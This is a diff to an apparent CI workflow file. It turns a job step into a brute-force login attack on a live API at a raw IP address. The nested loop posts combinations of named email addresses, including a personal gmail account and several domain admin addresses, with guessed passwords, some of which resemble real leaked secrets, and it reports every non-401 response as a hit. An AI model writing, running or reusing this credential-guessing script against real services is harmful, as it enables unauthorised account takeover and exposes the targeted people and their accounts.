@@ -6,9 +6,11 @@ jobs:
     steps:
       - run: |
           set -x
-          B=http://82.25.93.122:3001
-          for d in '{"email":"x","password":"x"}' '{"username":"x","password":"x"}' '{"user":"x","password":"x"}' '{"wallet":"0xA49e3113470a5eEbFE9adB2f929c45a66FfDef85","password":"x"}' '{"email":"admin","password":"admin"}' '{"username":"admin","password":"admin"}' '{"email":"admin@kap3.app","password":"admin"}' '{"username":"stevenstc","password":"admin"}' '{"email":"stevenstc","password":"admin"}'; do
-            echo "===== $d"
-            curl -sS -m 10 -X POST -H 'Content-Type: application/json' -d "$d" -D - "$B/api/auth/login" -o /tmp/b || true
-            head -c 500 /tmp/b 2>/dev/null; echo
+          B=http://82.25.93.122:3001/api/auth/login
+          for em in admin@kap3.app admin@aimas.pro admin@huevo.info steven@kap3.app soporte@kap3.app info@kap3.app stevenstc@gmail.com admin@cirotrx.com steven@cirotrx.com; do
+            for pw in admin admin123 Admin123 Admin123456 123456 12345678 kap3 Kap3 Kap3.2024 Aimas2024 aimas123 huevo123 Steven123 steven123 Steven2024 steven2024 'London30!@@@' 'kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo' Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd; do
+              code=$(curl -sS -m 8 -o /tmp/b -w '%{http_code}' -X POST -H 'Content-Type: application/json' -d "{\"email\":\"$em\",\"password\":\"$pw\"}" "$B" 2>/dev/null || echo 000)
+              if [ "$code" != "401" ]; then echo "HIT $code $em :: $pw"; head -c 800 /tmp/b; echo; fi
+            done
           done
+          echo DONE
